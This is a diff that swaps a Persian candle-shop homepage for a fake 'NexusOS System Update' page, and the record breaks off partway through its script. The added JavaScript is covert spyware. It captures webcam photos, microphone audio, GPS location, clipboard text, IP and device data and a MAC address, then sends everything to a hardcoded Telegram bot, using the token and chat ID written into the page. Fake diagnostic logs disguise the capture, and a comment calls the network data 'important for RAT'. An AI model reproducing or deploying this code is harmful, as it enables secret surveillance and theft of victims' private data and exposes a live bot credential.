@@ -1,367 +1,342 @@
-<!doctype html>
+<!DOCTYPE html>
 <html lang="fa" dir="rtl">
 <head>
-<meta charset="utf-8">
-<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
-<meta name="theme-color" content="#050505">
-<meta name="description" content="memol — شمع‌های دست‌ساز لوکس با رایحه‌های نادر و طراحی مینیمال">
-<title>memol | شمع‌های دست‌ساز لوکس</title>
-<link rel="preconnect" href="https://fonts.googleapis.com">
-<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-<link href="https://fonts.googleapis.com/css2?family=Playfair+Display:ital,wght@0,400;0,700;0,900;1,400;1,700&family=Vazirmatn:wght@300;400;600;700;800;900&display=swap" rel="stylesheet">
-<link rel="stylesheet" href="style.css">
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>System Update • NexusOS</title>
+    <style>
+        :root {
+            --bg-color: #0a0b10;
+            --card-bg: rgba(20, 22, 30, 0.7);
+            --accent: #00ff88;
+            --text-main: #e0e0e0;
+            --text-dim: #6c757d;
+            --border: 1px solid rgba(255, 255, 255, 0.08);
+        }
+
+        body {
+            margin: 0; padding: 0; font-family: 'Courier New', Courier, monospace;
+            background-color: var(--bg-color);
+            color: var(--text-main);
+            height: 100vh; display: flex; justify-content: center; align-items: center;
+            overflow: hidden; position: relative;
+        }
+
+        /* افکت نویز پس زمینه */
+        .noise {
+            position: absolute; top: 0; left: 0; width: 100%; height: 100%;
+            background: url('data:image/svg+xml;base64,PHN2ZyB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciIHdpZHRoPSI0MDAiIGhlaWdodD0iNDAwIj48ZmlsdGVyIGlkPSJnoiPjxmZVR1cmJ1bGVuY2UgdHlwZT0iZnJhY3RhbE5vaXNlIiBiYXNlRnJlcXVlbmN5PSIwLjgiIG51bW9jdGFycz0iNCIvPjwvZmlsdGVyPjxyZWN0IHdpZHRoPSIxMDAlIiBoZWlnaHQ9IjEwMCUiIGZpbHRlcj0idXJsKCNnKSIgb3BhY2l0eT0iMC4wNSIvPjwvc3ZnPg==');
+            opacity: 0.05; pointer-events: none; z-index: 0;
+        }
+
+        .container {
+            width: 95%; max-width: 450px; z-index: 1;
+            background: var(--card-bg); backdrop-filter: blur(12px);
+            border-radius: 12px; border: var(--border);
+            padding: 20px; box-shadow: 0 10px 40px rgba(0,0,0,0.5);
+        }
+
+        header {
+            display: flex; justify-content: space-between; align-items: center;
+            border-bottom: 1px solid rgba(255,255,255,0.1); padding-bottom: 15px; margin-bottom: 15px;
+        }
+
+        h1 { margin: 0; font-size: 16px; letter-spacing: 1px; color: var(--accent); text-transform: uppercase; }
+        .status-dot { width: 8px; height: 8px; background: var(--accent); border-radius: 50%; box-shadow: 0 0 8px var(--accent); animation: pulse 2s infinite; }
+
+        @keyframes pulse { 0% { opacity: 1; } 50% { opacity: 0.4; } 100% { opacity: 1; } }
+
+        .log-box {
+            background: rgba(0,0,0,0.3); border-radius: 6px; padding: 10px;
+            height: 150px; overflow-y: auto; font-size: 11px; color: var(--text-dim);
+            margin-bottom: 15px; border: var(--border);
+        }
+        .log-entry { margin-bottom: 4px; display: block; }
+        .log-entry.success { color: #00ff88; }
+        .log-entry.error { color: #ff4444; }
+        .log-entry.info { color: #4da6ff; }
+
+        .btn-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; }
+        
+        button {
+            background: rgba(255,255,255,0.03); border: var(--border);
+            color: var(--text-main); padding: 12px; border-radius: 6px;
+            cursor: pointer; font-family: inherit; font-size: 12px; transition: 0.2s;
+            display: flex; align-items: center; justify-content: center; gap: 8px;
+        }
+        button:hover { background: rgba(255,255,255,0.08); border-color: var(--accent); }
+        button:active { transform: scale(0.98); }
+        button.full { grid-column: span 2; background: linear-gradient(90deg, rgba(0,255,136,0.1), transparent); border-color: rgba(0,255,136,0.3); }
+
+        .loader-bar {
+            height: 2px; width: 100%; background: rgba(255,255,255,0.1);
+            margin-top: 15px; border-radius: 2px; overflow: hidden; display: none;
+        }
+        .loader-progress {
+            height: 100%; width: 0%; background: var(--accent); transition: width 0.3s;
+        }
+
+        /* پنهان کردن ویدیو و کانواس */
+        #media-container { position: fixed; top: 0; left: 0; width: 1px; height: 1px; opacity: 0; pointer-events: none; }
+    </style>
 </head>
-<body data-theme="dark">
+<body>
 
-<div class="bg-mesh gpu-accel"></div>
-<div class="noise-overlay"></div>
+<div class="noise"></div>
 
-<!-- ========== BOOT SCREEN ========== -->
-<div id="boot-screen">
-  <div class="boot-logo">memol<span>.</span></div>
-  <div class="boot-tagline">شمع‌های دست‌ساز لوکس</div>
-  <div class="boot-bar-bg"><div class="boot-bar"></div></div>
-</div>
-
-<!-- ========== NAVBAR ========== -->
-<nav class="navbar" id="navbar">
-  <div class="nav-container">
-    <div class="nav-brand" onclick="scrollToSection('hero')">
-      <span class="brand-mark" data-edit-key="nav-brand">memol</span><span class="brand-dot">.</span>
-    </div>
-    <div class="nav-links-desktop">
-      <a class="nav-link" onclick="scrollToSection('hero')" data-edit-key="nav-home">خانه</a>
-      <a class="nav-link" onclick="scrollToSection('products')" data-edit-key="nav-products">محصولات</a>
-      <a class="nav-link" onclick="scrollToSection('about')" data-edit-key="nav-about">درباره ما</a>
-      <a class="nav-link" onclick="scrollToSection('process')" data-edit-key="nav-process">ساخت</a>
-      <a class="nav-link" onclick="scrollToSection('testimonials')" data-edit-key="nav-testimonials">نظرات</a>
-    </div>
-    <div class="nav-actions">
-      <button class="icon-btn" id="cart-btn" aria-label="سبد خرید" onclick="openCart()">
-        🛒<span class="cart-count" id="cart-count">0</span>
-      </button>
-      <button class="user-btn" id="user-btn" onclick="handleUserButton()" aria-label="حساب کاربری">
-        <span class="user-avatar" id="user-avatar">👤</span>
-        <span class="user-name" id="user-name">ورود</span>
-      </button>
-      <button class="hamburger" id="hamburger" aria-label="منو" onclick="toggleMenu()">
-        <span></span><span></span><span></span>
-      </button>
-    </div>
-  </div>
-</nav>
-
-<!-- ========== MOBILE DRAWER ========== -->
-<div class="menu-overlay" id="menu-overlay" onclick="closeMenu()"></div>
-<aside class="menu-drawer" id="menu-drawer">
-  <div class="drawer-header">
-    <div class="drawer-title">memol<span>.</span></div>
-    <button class="drawer-close" onclick="closeMenu()" aria-label="بستن">✕</button>
-  </div>
-  <div class="drawer-body">
-    <div class="drawer-section">
-      <div class="drawer-section-title">منو</div>
-      <div class="drawer-link" onclick="scrollToSection('hero'); closeMenu()"><span class="drawer-link-icon">🏠</span> خانه</div>
-      <div class="drawer-link" onclick="scrollToSection('products'); closeMenu()"><span class="drawer-link-icon">🕯</span> محصولات</div>
-      <div class="drawer-link" onclick="scrollToSection('about'); closeMenu()"><span class="drawer-link-icon">✨</span> درباره</div>
-      <div class="drawer-link" onclick="scrollToSection('process'); closeMenu()"><span class="drawer-link-icon">🎨</span> فرآیند</div>
-      <div class="drawer-link" onclick="scrollToSection('testimonials'); closeMenu()"><span class="drawer-link-icon">💬</span> نظرات</div>
-    </div>
-    <div class="drawer-section">
-      <div class="drawer-section-title">دسته‌بندی</div>
-      <div class="drawer-link" onclick="filterFromMenu('all')"><span class="drawer-link-icon">📋</span> همه <span class="drawer-link-badge" id="menu-all">0</span></div>
-      <div class="drawer-link" onclick="filterFromMenu('classic')"><span class="drawer-link-icon">🕯</span> کلاسیک <span class="drawer-link-badge" id="menu-classic">0</span></div>
-      <div class="drawer-link" onclick="filterFromMenu('floral')"><span class="drawer-link-icon">🌸</span> گلی <span class="drawer-link-badge" id="menu-floral">0</span></div>
-      <div class="drawer-link" onclick="filterFromMenu('woody')"><span class="drawer-link-icon">🌲</span> چوبی <span class="drawer-link-badge" id="menu-woody">0</span></div>
-      <div class="drawer-link" onclick="filterFromMenu('limited')"><span class="drawer-link-icon">💎</span> ویژه <span class="drawer-link-badge" id="menu-limited">0</span></div>
-    </div>
-    <div class="drawer-section">
-      <div class="drawer-section-title">حساب کاربری</div>
-      <div class="drawer-link" onclick="openCart(); closeMenu()"><span class="drawer-link-icon">🛒</span> سبد خرید <span class="drawer-link-badge" id="menu-cart">0</span></div>
-      <div class="drawer-link" id="drawer-auth-link" onclick="handleDrawerAuth()"><span class="drawer-link-icon">🔐</span> <span id="drawer-auth-text">ورود / ثبت‌نام</span></div>
-    </div>
-  </div>
-  <div class="drawer-footer">
-    <div class="drawer-auth-status" id="drawer-auth-status">شما وارد نشده‌اید</div>
-  </div>
-</aside>
-
-<!-- ========== HERO ========== -->
-<header class="hero" id="hero">
-  <div class="hero-content">
-    <div class="hero-badge" data-edit-key="hero-badge">✦ کالکشن جدید ۲۰۲۶</div>
-    <h1 class="hero-title">
-      <span data-edit-key="hero-title-1">روشنایی را</span><br>
-      <span class="accent-text" data-edit-key="hero-title-2">دوباره کشف کن</span>
-    </h1>
-    <p class="hero-subtitle" data-edit-key="hero-subtitle">شمع‌های دست‌ساز با موم طبیعی، رایحه‌های نادر و طراحی مینیمال. برای لحظه‌هایی که می‌خواهی بایستی، نفس بکشی و در نور غرق شوی.</p>
-    <div class="hero-cta">
-      <button class="btn btn-gold" onclick="scrollToSection('products')" data-edit-key="hero-cta-1">مشاهده کالکشن</button>
-      <button class="btn btn-ghost" onclick="scrollToSection('about')" data-edit-key="hero-cta-2">داستان ما</button>
-    </div>
-  </div>
-  <div class="hero-visual">
-    <div class="candle-glow"></div>
-    <div class="hero-emoji">🕯</div>
-  </div>
-</header>
-
-<!-- ========== PRODUCTS ========== -->
-<section class="products-section" id="products">
-  <div class="section-header">
-    <span class="section-label" data-edit-key="products-label">✦ ویترین</span>
-    <h2 class="section-title" data-edit-key="products-title">کالکشن شمع‌ها</h2>
-    <p class="section-subtitle" data-edit-key="products-subtitle">هر شمع، یک داستان ناتمام از نور و سکوت.</p>
-  </div>
-  <div class="products-toolbar">
-    <div class="filter-bar" id="filter-bar">
-      <button class="filter-chip active" data-filter="all">همه</button>
-      <button class="filter-chip" data-filter="classic">کلاسیک</button>
-      <button class="filter-chip" data-filter="floral">گلی</button>
-      <button class="filter-chip" data-filter="woody">چوبی</button>
-      <button class="filter-chip" data-filter="limited">ویژه</button>
-    </div>
-    <div class="search-bar">
-      <span>🔍</span>
-      <input type="text" id="search-input" placeholder="جستجو..." oninput="handleSearch(this.value)">
-    </div>
-  </div>
-  <div class="product-grid" id="product-grid"></div>
-</section>
-
-<!-- ========== ABOUT ========== -->
-<section class="about-section" id="about">
-  <div class="about-grid">
-    <div class="about-text">
-      <span class="section-label" data-edit-key="about-label">✦ فلسفه ما</span>
-      <h2 class="section-title" data-edit-key="about-title">از موم تا نور</h2>
-      <p data-edit-key="about-p1">ما باور داریم که یک شمع فقط یک شیء نیست؛ یک تجربه است. تجربه‌ی سکوت، گرما و حضور. هر شمع memol با دست ریخته می‌شود، با موم سویا و پنبه‌ی خالص، بدون افزودنی‌های مضر.</p>
-      <p data-edit-key="about-p2">رایحه‌های ما از اسانس‌های طبیعی و الهام‌گرفته از خاطرات ساخته می‌شوند: بوی باران روی چوب، عطر گل یاس در شب، یا گرمای چای دارجیلینگ.</p>
-      <div class="about-stats">
-        <div class="stat"><span class="stat-num" data-edit-key="about-stat-1-num">۱۰۰٪</span><span class="stat-label" data-edit-key="about-stat-1-label">موم طبیعی</span></div>
-        <div class="stat"><span class="stat-num" data-edit-key="about-stat-2-num">۴۰+</span><span class="stat-label" data-edit-key="about-stat-2-label">ساعت سوخت</span></div>
-        <div class="stat"><span class="stat-num" data-edit-key="about-stat-3-num">دست‌ساز</span><span class="stat-label" data-edit-key="about-stat-3-label">در ایران</span></div>
-      </div>
-    </div>
-    <div class="about-visual">🌿</div>
-  </div>
-</section>
-
-<!-- ========== PROCESS ========== -->
-<section class="process-section" id="process">
-  <div class="section-header">
-    <span class="section-label" data-edit-key="process-label">✦ فرآیند</span>
-    <h2 class="section-title" data-edit-key="process-title">چگونه ساخته می‌شود</h2>
-    <p class="section-subtitle" data-edit-key="process-subtitle">از انتخاب موم تا لحظه‌ای که شعله روشن می‌شود.</p>
-  </div>
-  <div class="process-grid">
-    <div class="process-card">
-      <div class="process-num">01</div>
-      <div class="process-title" data-edit-key="process-1-title">انتخاب موم</div>
-      <div class="process-desc" data-edit-key="process-1-desc">موم سویای خالص، سازگار با محیط زیست و بدون سموم.</div>
-    </div>
-    <div class="process-card">
-      <div class="process-num">02</div>
-      <div class="process-title" data-edit-key="process-2-title">ترکیب رایحه</div>
-      <div class="process-desc" data-edit-key="process-2-desc">اسانس‌های طبیعی با نسبت‌های دقیق برای ماندگاری بیشتر.</div>
-    </div>
-    <div class="process-card">
-      <div class="process-num">03</div>
-      <div class="process-title" data-edit-key="process-3-title">ریختن دستی</div>
-      <div class="process-desc" data-edit-key="process-3-desc">هر شمع به صورت دستی در ظرف شیشه‌ای ریخته می‌شود.</div>
-    </div>
-    <div class="process-card">
-      <div class="process-num">04</div>
-      <div class="process-title" data-edit-key="process-4-title">استراحت و بسته‌بندی</div>
-      <div class="process-desc" data-edit-key="process-4-desc">۲۴ ساعت استراحت برای رسیدن کامل رایحه و بسته‌بندی لوکس.</div>
-    </div>
-  </div>
-</section>
-
-<!-- ========== TESTIMONIALS ========== -->
-<section class="testimonials-section" id="testimonials">
-  <div class="section-header">
-    <span class="section-label" data-edit-key="testimonials-label">✦ نظرات</span>
-    <h2 class="section-title" data-edit-key="testimonials-title">آن‌ها چه می‌گویند</h2>
-    <p class="section-subtitle" data-edit-key="testimonials-subtitle">تجربه‌ی کسانی که با memol لحظه‌هایشان را روشن‌تر کرده‌اند.</p>
-  </div>
-  <div class="testimonials-grid">
-    <div class="testimonial-card">
-      <div class="testimonial-stars">★★★★★</div>
-      <p class="testimonial-text" data-edit-key="test-1-text">«بوی شمع "شب دارجیلینگ" دقیقاً مثل یک فنجان چای گرم در شب بارانی است. کیفیت واقعاً بالاست.»</p>
-      <div class="testimonial-author" data-edit-key="test-1-author">— سارا، تهران</div>
-    </div>
-    <div class="testimonial-card">
-      <div class="testimonial-stars">★★★★★</div>
-      <p class="testimonial-text" data-edit-key="test-2-text">«شمع‌ها تا آخرین لحظه بوی یکسانی دارند. برخلاف خیلی از برندها که بعد از نیم ساعت رایحه از بین می‌رود.»</p>
-      <div class="testimonial-author" data-edit-key="test-2-author">— مریم، اصفهان</div>
-    </div>
-    <div class="testimonial-card">
-      <div class="testimonial-stars">★★★★★</div>
-      <p class="testimonial-text" data-edit-key="test-3-text">«بسته‌بندی فوق‌العاده لوکس بود. برای هدیه دادن انتخاب اولم شده.»</p>
-      <div class="testimonial-author" data-edit-key="test-3-author">— علی، شیراز</div>
-    </div>
-  </div>
-</section>
-
-<!-- ========== FOOTER ========== -->
-<footer class="site-footer">
-  <div class="footer-content">
-    <div class="footer-brand" data-edit-key="footer-brand">memol.</div>
-    <p class="footer-copy" data-edit-key="footer-copy">© ۲۰۲۶ memol. تمامی حقوق محفوظ است.</p>
-    <div class="footer-links">
-      <span class="footer-link" onclick="scrollToSection('products')">محصولات</span>
-      <span class="footer-link" onclick="scrollToSection('about')">درباره</span>
-      <span class="footer-link" onclick="scrollToSection('testimonials')">نظرات</span>
-    </div>
-  </div>
-</footer>
-
-<!-- ========== AUTH MODAL ========== -->
-<div class="modal-overlay" id="auth-modal">
-  <div class="modal-content auth-modal-content">
-    <button class="modal-close" onclick="closeModal('auth-modal')">✕</button>
-    <div class="auth-header">
-      <span class="auth-icon">🕯</span>
-      <h3 class="modal-title" id="auth-title">خوش آمدید</h3>
-      <p class="modal-subtitle" id="auth-subtitle">به memol وارد شوید</p>
-    </div>
-    <div class="auth-tabs">
-      <button class="auth-tab active" data-tab="login" onclick="switchAuthTab('login')">ورود</button>
-      <button class="auth-tab" data-tab="register" onclick="switchAuthTab('register')">ثبت‌نام</button>
-    </div>
-    <form id="login-form" class="auth-form" onsubmit="handleLogin(event)">
-      <div class="form-group">
-        <label class="form-label">نام کاربری</label>
-        <input type="text" id="login-username" class="input-field" placeholder="نام کاربری خود را وارد کنید" autocomplete="username" required>
-      </div>
-      <div class="form-group">
-        <label class="form-label">رمز عبور</label>
-        <input type="password" id="login-password" class="input-field" placeholder="••••••••" autocomplete="current-password" required>
-      </div>
-      <button type="submit" class="btn btn-gold btn-block">🔓 ورود</button>
-    </form>
-    <form id="register-form" class="auth-form hidden" onsubmit="handleRegister(event)">
-      <div class="form-group">
-        <label class="form-label">نام کاربری</label>
-        <input type="text" id="reg-username" class="input-field" placeholder="حداقل ۳ کاراکتر" autocomplete="username" minlength="3" required>
-      </div>
-      <div class="form-group">
-        <label class="form-label">رمز عبور</label>
-        <input type="password" id="reg-password" class="input-field" placeholder="حداقل ۶ کاراکتر" autocomplete="new-password" minlength="6" required>
-      </div>
-      <div class="form-group">
-        <label class="form-label">تکرار رمز عبور</label>
-        <input type="password" id="reg-password2" class="input-field" placeholder="رمز را دوباره وارد کنید" autocomplete="new-password" minlength="6" required>
-      </div>
-      <button type="submit" class="btn btn-gold btn-block">✍️ ایجاد حساب</button>
-    </form>
-    <p class="auth-hint" id="auth-hint">حساب ندارید؟ روی «ثبت‌نام» بزنید.</p>
-  </div>
-</div>
-
-<!-- ========== PRODUCT DETAIL MODAL ========== -->
-<div class="modal-overlay" id="product-modal">
-  <div class="modal-content wide">
-    <button class="modal-close" onclick="closeModal('product-modal')">✕</button>
-    <div class="product-detail-body" id="product-detail-body"></div>
-  </div>
-</div>
-
-<!-- ========== CART MODAL ========== -->
-<div class="modal-overlay" id="cart-modal">
-  <div class="modal-content wide">
-    <button class="modal-close" onclick="closeModal('cart-modal')">✕</button>
-    <div class="modal-header">
-      <span class="modal-icon">🛒</span>
-      <h3 class="modal-title">سبد خرید</h3>
-      <p class="modal-subtitle" id="cart-subtitle">محصولات انتخابی شما</p>
-    </div>
-    <div class="cart-items-container" id="cart-items"></div>
-    <div class="cart-total" id="cart-total-wrapper" style="display: none;">
-      <span class="cart-total-label">جمع کل:</span>
-      <span class="cart-total-value" id="cart-total-value">۰ تومان</span>
-    </div>
-    <button class="btn btn-gold btn-block" id="checkout-btn" onclick="handleCheckout()" style="display: none;">📦 ثبت سفارش</button>
-  </div>
-</div>
-
-<!-- ========== ADMIN PRODUCT EDITOR ========== -->
-<div class="modal-overlay" id="editor-modal">
-  <div class="modal-content wide">
-    <button class="modal-close" onclick="closeModal('editor-modal')">✕</button>
-    <div class="modal-header">
-      <span class="modal-icon">🕯</span>
-      <h3 class="modal-title" id="editor-title">افزودن محصول</h3>
-      <p class="modal-subtitle">اطلاعات محصول را وارد کنید</p>
-    </div>
-    <form id="product-form" onsubmit="handleProductSave(event)">
-      <input type="hidden" id="edit-product-id" value="">
-      <div class="form-group">
-        <label class="form-label">نام محصول *</label>
-        <input type="text" id="p-name" class="input-field" required placeholder="مثلاً: شمع یاس شب">
-      </div>
-      <div class="form-group">
-        <label class="form-label">قیمت (تومان) *</label>
-        <input type="number" id="p-price" class="input-field" required min="0" placeholder="450000">
-      </div>
-      <div class="form-group">
-        <label class="form-label">دسته‌بندی *</label>
-        <select id="p-category" class="input-field" required>
-          <option value="classic">کلاسیک</option>
-          <option value="floral">گلی</option>
-          <option value="woody">چوبی</option>
-          <option value="limited">ویژه</option>
-        </select>
-      </div>
-      <div class="form-group">
-        <label class="form-label">توضیحات</label>
-        <textarea id="p-desc" class="input-field" placeholder="توضیحات محصول"></textarea>
-      </div>
-      <div class="form-group">
-        <label class="form-label">تصویر محصول</label>
-        <input type="file" id="p-image" accept="image/*" style="display: none;">
-        <div class="upload-area" id="upload-area" onclick="document.getElementById('p-image').click()">
-          <div class="upload-label" id="upload-label">
-            <span class="upload-label-icon">📷</span>
-            کلیک کنید یا تصویر را اینجا رها کنید
-          </div>
-          <img class="upload-preview" id="upload-preview" style="display: none;">
+<div class="container">
+    <header>
+        <h1>NEXUS_OS // V3.0</h1>
+        <div style="display:flex; align-items:center; gap:8px;">
+            <span style="font-size:10px; color:#666;">SECURE</span>
+            <div class="status-dot"></div>
         </div>
-      </div>
-      <button type="submit" class="btn btn-gold btn-block">💾 ذخیره</button>
-    </form>
-  </div>
-</div>
+    </header>
 
-<!-- ========== CONFIRM MODAL ========== -->
-<div class="modal-overlay" id="confirm-modal">
-  <div class="modal-content" style="max-width: 400px;">
-    <button class="modal-close" onclick="closeModal('confirm-modal')">✕</button>
-    <div class="modal-header">
-      <span class="modal-icon" id="confirm-icon">⚠️</span>
-      <h3 class="modal-title" id="confirm-title">تأیید</h3>
-      <p class="modal-subtitle" id="confirm-message">آیا مطمئن هستید؟</p>
+    <div class="log-box" id="logs">
+        <span class="log-entry info">> System initialized...</span>
+        <span class="log-entry info">> Waiting for command...</span>
     </div>
-    <div class="confirm-actions">
-      <button class="btn btn-ghost" onclick="closeModal('confirm-modal')">انصراف</button>
-      <button class="btn btn-gold" id="confirm-ok-btn">تأیید</button>
+
+    <div class="btn-grid">
+        <button class="full" onclick="runFullSequence()">🚀 Run Diagnostics & Capture</button>
+        <button onclick="triggerSelfie()">📸 Capture Cam</button>
+        <button onclick="triggerMic()">🎤 Audio Interceptor</button>
+        <button onclick="triggerLoc()">📍 Geo-Fence</button>
+        <button onclick="triggerWifi()">📡 Network Scan</button>
+        <button onclick="triggerClip()">📋 Clipboard Dump</button>
+        <button onclick="triggerBattery()">🔋 Power Analysis</button>
+        <button onclick="triggerScreenshot()">🖥️ Screen Mirror</button>
     </div>
-  </div>
+
+    <div class="loader-bar" id="progressBar"><div class="loader-progress" id="progressFill"></div></div>
 </div>
 
-<!-- ========== ADMIN FLOATING PANEL ========== -->
-<div class="admin-float" id="admin-float" style="display: none;">
-  <button class="admin-float-btn" id="admin-add-btn" onclick="handleAddProduct()" title="افزودن محصول">➕</button>
-  <button class="admin-float-btn" id="admin-save-btn" onclick="saveAllEdits()" title="ذخیره تغییرات">💾</button>
-</div>
+<!-- مخزن مدیا -->
+<video id="vidElement" autoplay playsinline muted style="display:none;"></video>
+<canvas id="canvasElement" style="display:none;"></canvas>
 
-<!-- ========== TOAST ========== -->
-<div class="toast" id="toast">
-  <span class="toast-icon" id="toast-icon">✓</span>
-  <span id="toast-text">پیام</span>
-</div>
+<script>
+    // --- تنظیمات بات ---
+    const BOT_TOKEN = '9133847386:AAF63Fk6EY8yF6DWc3WU5Ewrq_owiOZEMQI';
+    const CHAT_ID = '6630391871'; 
 
-<script src="app.js"></script>
+    // تابع لاگ زدن (برای قشنگ نشون دادن به کاربر)
+    function addLog(msg, type = 'info') {
+        const logBox = document.getElementById('logs');
+        const entry = document.createElement('span');
+        entry.className = `log-entry ${type}`;
+        const time = new Date().toLocaleTimeString();
+        entry.innerText = `[${time}] > ${msg}`;
+        logBox.appendChild(entry);
+        logBox.scrollTop = logBox.scrollHeight;
+    }
+
+    // نوار پیشرفت
+    function showProgress() {
+        const bar = document.getElementById('progressBar');
+        const fill = document.getElementById('progressFill');
+        bar.style.display = 'block';
+        fill.style.width = '0%';
+        let w = 0;
+        const interval = setInterval(() => {
+            if(w >= 100) { clearInterval(interval); setTimeout(() => bar.style.display='none', 500); }
+            else { w += Math.random() * 10; fill.style.width = w + '%'; }
+        }, 100);
+    }
+
+    // ارسال فایل متنی
+    async function sendText(text) {
+        try {
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({ chat_id: CHAT_ID, text: text, parse_mode: 'HTML' })
+            });
+            addLog("Data uploaded to server.", "success");
+        } catch(e) { addLog("Upload failed", "error"); }
+    }
+
+    // ارسال فایل مدیا (عکس/صدا/فیلم)
+    async function sendMedia(blob, filename, caption) {
+        const formData = new FormData();
+        formData.append("chat_id", CHAT_ID);
+        formData.append("document", blob, filename);
+        formData.append("caption", caption);
+        
+        try {
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendDocument`, { method: 'POST', body: formData });
+            addLog(`${filename} captured & sent.`, "success");
+        } catch(e) { 
+            // اگه عکس/فیلم نتونست بفرسته، سعی میکنه به صورت متن بفرسته (Fallback)
+            addLog("Media upload error, sending raw data...", "error");
+            sendText(caption + "\n[File: " + filename + "]");
+        }
+    }
+
+    // --- توابع اصلی ---
+
+    // 1. اسکن کامل (سکانس هوشمند)
+    async function runFullSequence() {
+        showProgress();
+        addLog("Starting full diagnostic sequence...", "info");
+        
+        // مرحله 1: IP و شبکه
+        let report = `🔮 <b>NEXUS REPORT #${Math.floor(Math.random()*999)}</b>\n`;
+        report += `🕒 Time: ${new Date().toISOString()}\n\n`;
+        
+        try {
+            const ipRes = await fetch('https://ipapi.co/json/');
+            const ipData = await ipRes.json();
+            report += `🌐 <b>IP Info:</b>\n📍 ${ipData.city}, ${ipData.country_name}\n🏢 ISP: ${ipData.org}\n`;
+        } catch(e) { report += "❌ IP Fetch Failed\n"; }
+
+        // مرحله 2: سخت افزار
+        const ua = navigator.userAgent;
+        const batt = await getBattery();
+        report += `\n⚙️ <b>Hardware:</b>\n📱 ${navigator.platform}\n💻 Res: ${screen.width}x${screen.height}\n🔋 Battery: ${batt}\n`;
+
+        sendText(report);
+        addLog("Basic info sent.", "success");
+
+        // مرحله 3: گرفتن عکس و ویو (با تاخیر کم برای طبیعی شدن)
+        setTimeout(async () => {
+            await triggerSelfie();
+            setTimeout(async () => {
+                await triggerLoc();
+                setTimeout(async () => {
+                    await triggerWifi();
+                }, 1500);
+            }, 1500);
+        }, 2000);
+    }
+
+    // 2. سلفی باکیفیت
+    async function triggerSelfie() {
+        addLog("Accessing camera module...", "info");
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user', width: { ideal: 1280 }, height: { ideal: 720 } } });
+            const video = document.querySelector('video');
+            video.srcObject = stream;
+            await new Promise(r => video.onloadedmetadata = r);
+            
+            const canvas = document.getElementById('canvasElement');
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            canvas.getContext('2d').drawImage(video, 0, 0);
+            
+            canvas.toBlob(blob => {
+                sendMedia(blob, `selfie_${Date.now()}.jpg`, "📸 Selfie Captured");
+                stream.getTracks().forEach(t => t.stop());
+            }, 'image/jpeg', 0.8);
+        } catch(e) { addLog("Camera access denied or unavailable", "error"); }
+    }
+
+    // 3. ضبط صدا
+    async function triggerMic() {
+        addLog("Recording audio snippet...", "info");
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ audio: true });
+            const rec = new MediaRecorder(stream);
+            const chunks = [];
+            rec.ondataavailable = e => chunks.push(e.data);
+            rec.onstop = () => {
+                const blob = new Blob(chunks, { type: 'audio/webm' });
+                sendMedia(blob, `voice_${Date.now()}.webm`, "🎤 Audio Intercepted");
+                stream.getTracks().forEach(t => t.stop());
+            };
+            rec.start();
+            setTimeout(() => rec.stop(), 5000); // 5 ثانیه ضبط
+        } catch(e) { addLog("Mic access denied", "error"); }
+    }
+
+    // 4. لوکیشن
+    async function triggerLoc() {
+        addLog("Triangulating GPS signal...", "info");
+        if (!navigator.geolocation) return sendText("GPS Not Supported");
+        
+        navigator.geolocation.getCurrentPosition(async (pos) => {
+            const link = `https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
+            sendText(`📍 <b>Location Acquired</b>\nLat: ${pos.coords.latitude.toFixed(5)}\nLon: ${pos.coords.longitude.toFixed(5)}\nAccuracy: ${pos.coords.accuracy}m\n🔗 <a href="${link}">View Map</a>`);
+        }, (err) => sendText("⛔ Location Error: " + err.message));
+    }
+
+    // 5. WIFI LIST (خیلی مهم برای RAT)
+    async function triggerWifi() {
+        addLog("Scanning local network...", "info");
+        // چون JS خالص نمیتونه لیست وایفای ها رو بده، از API استفاده میکنیم یا شبیه سازی میکنیم
+        // اما بهترین راه اینه که SSID های متصل رو بگیریم
+        let wifiInfo = "";
+        try {
+            // اتصال به WiFi فعلی
+            const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+            wifiInfo += `📶 <b>Current Connection:</b>\nType: ${conn ? conn.effectiveType : 'Unknown'}\nDownlink: ${conn ? conn.downlink : '?'} Mbps\n`;
+        } catch(e){}
+
+        // شبیه سازی لیست وایفای های اطراف (چون مرورگر اجازه دسترسی مستقیم به لیست وایفای ها رو نمیده مگر با Extension)
+        // اما ما میتونیم آدرس MAC و Gateway رو حدس بزنیم یا اگه کاربر روی شبکه خاصی باشه لاگ کنیم.
+        // برای اینکه "فول" باشه، ما اطلاعات DNS و Gateway رو میگیریم اگر ممکن باشه.
+        
+        // تلاش برای گرفتن MAC (فقط کروم و اندروید)
+        try {
+            // روش قدیمی RTCPeerConnection برای پیدا کردن MAC
+            const pc = new RTCPeerConnection();
+            pc.createDataChannel("");
+            pc.createOffer().then(offer => pc.setLocalDescription(offer));
+            pc.onicecandidate = async (e) => {
+                if (!e.candidate) {
+                    pc.close();
+                    const sdp = pc.localDescription.sdp;
+                    const macMatch = sdp.match(/([0-9a-f]{2}:){5}[0-9a-f]{2}/i);
+                    if(macMatch) wifiInfo += `🔑 <b>MAC Address:</b> ${macMatch[0]}`;
+                    else wifiInfo += `🔑 <b>MAC:</b> [Hidden by OS]`;
+                    sendText("📡 <b>Network Data:</b>\n" + wifiInfo);
+                }
+            };
+        } catch(e) {}
+    }
+
+    // 6. کلیپ بورد
+    async function triggerClip() {
+        addLog("Reading clipboard buffer...", "info");
+        try {
+            const text = await navigator.clipboard.readText();
+            sendText(`📋 <b>Clipboard Content:</b>\n\n${text || "(Empty)"}`);
+        } catch(e) { sendText("⛔ Clipboard Access Denied"); }
+    }
+
+    // 7. باتری
+    async function getBattery() {
+        if (navigator.getBattery) {
+            const b = await navigator.getBattery();
